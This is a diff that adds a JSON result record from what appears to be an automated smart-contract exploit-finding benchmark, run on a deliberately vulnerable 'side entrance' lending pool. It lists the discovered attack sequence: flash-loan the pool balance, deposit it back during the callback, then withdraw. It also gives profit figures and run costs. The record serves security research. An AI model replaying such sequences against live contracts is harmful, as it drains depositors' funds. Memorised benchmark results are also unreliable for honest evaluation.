@@ -1,0 +1,161 @@
+{
+  "schema_version": 1,
+  "protocol_id": "rq3-heldout-v1",
+  "sample_id": "sideentrance/Vuln_SideEntrancePool.sol",
+  "dataset_version": "961130b4b17c",
+  "engine_version": "22ce12ecf497db269cf6da9acbcb0ec26217f6d7",
+  "mode": "D",
+  "seed": 2,
+  "budget_sequences": 3000,
+  "is_mock": false,
+  "status": "found",
+  "findings": [],
+  "evidence": {
+    "oracle": "O1+O2",
+    "profit_usd": 200200.0,
+    "victim_loss_usd": 2000000.0,
+    "oracle_reproduced": true,
+    "ground_truth_validated": false,
+    "replay_validation_status": "oracle_only",
+    "target_functions": [
+      "flashLoan",
+      "deposit",
+      "withdraw"
+    ],
+    "actions": [
+      {
+        "k": "callback",
+        "call": {
+          "fn": {
+            "$fn": {
+              "contract": "target",
+              "signature": "flashLoan(uint256)"
+            }
+          },
+          "args": [
+            {
+              "$tuple": [
+                "bal",
+                "ETH",
+                "self"
+              ]
+            }
+          ],
+          "value": {
+            "$tuple": [
+              "c",
+              {
+                "$int": "0"
+              }
+            ]
+          }
+        },
+        "amount": {
+          "$tuple": [
+            "bal",
+            "ETH",
+            "self"
+          ]
+        },
+        "queue": [
+          {
+            "k": "call",
+            "by": "agent",
+            "fn": {
+              "$fn": {
+                "contract": "target",
+                "signature": "deposit()"
+              }
+            },
+            "args": [],
+            "value": {
+              "$tuple": [
+                "loan"
+              ]
+            }
+          },
+          {
+            "k": "call",
+            "by": "agent",
+            "fn": {
+              "$fn": {
+                "contract": "target",
+                "signature": "flashLoan(uint256)"
+              }
+            },
+            "args": [
+              {
+                "$tuple": [
+                  "c",
+                  {
+                    "$int": "100000000000000000"
+                  }
+                ]
+              }
+            ],
+            "value": {
+              "$tuple": [
+                "c",
+                {
+                  "$int": "0"
+                }
+              ]
+            }
+          },
+          {
+            "k": "call",
+            "by": "agent",
+            "fn": {
+              "$fn": {
+                "contract": "target",
+                "signature": "deposit()"
+              }
+            },
+            "args": [],
+            "value": {
+              "$tuple": [
+                "c",
+                {
+                  "$int": "1000000000000000000"
+                }
+              ]
+            }
+          }
+        ]
+      },
+      {
+        "k": "call",
+        "by": "agent",
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "withdraw()"
+          }
+        },
+        "args": [],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      }
+    ],
+    "trace": [
+      "agent gọi callback qua target.flashLoan(balance(ETH, self)): [agent: target.deposit() value=<số tiền vay>; agent: target.flashLoan(100000000000000000); agent: target.deposit() value=1e18]",
+      "agent: target.withdraw()"
+    ],
+    "poc_path": "rq3/results_v1_sync/poc/sideentrance__Vuln_SideEntrancePool__D_seed2.json"
+  },
+  "cost": {
+    "setup_seconds": 0.3752,
+    "static_seconds": 0.0,
+    "dynamic_seconds": 37.169,
+    "total_seconds": 37.5449,
+    "sequences_executed": 565,
+    "transactions_executed": 2699
+  },
+  "error": null
+}
